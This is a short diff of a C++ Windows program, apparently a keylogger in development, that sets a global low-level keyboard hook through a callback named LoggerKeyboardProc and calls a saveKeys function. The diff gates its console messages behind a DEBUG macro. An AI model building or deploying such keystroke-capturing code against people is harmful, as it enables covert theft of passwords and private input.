@@ -6,6 +6,10 @@
 #include <vector>
 #include <string>
 
+#if 1
+    #define DEBUG
+#endif
+
 using namespace std;
 
 
@@ -31,8 +35,6 @@ LRESULT CALLBACK LoggerKeyboardProc(
 ){
 
 
-
-
 return CallNextHookEx(NULL,nCode,wParam, lParam);
 }
 
@@ -42,11 +44,18 @@ int main() {
     HHOOK KbdHook = SetWindowsHookExW( WH_KEYBOARD_LL,  LoggerKeyboardProc, NULL, 0);
     if (KbdHook == NULL )
     {
-        std::cout << "Fail NULL" << std::endl;
+        #ifdef DEBUG
+            std::cout << "Fail NULL" << std::endl;
+        #endif
+        return -1;
+
     } else {
-        std::cout << "Success over 1" << std::endl;
+        #ifdef DEBUG
+            std::cout << "Success over 1" << std::endl;
+        #endif
     }
     
     saveKeys('Q');
+    return 0;
 } 
  
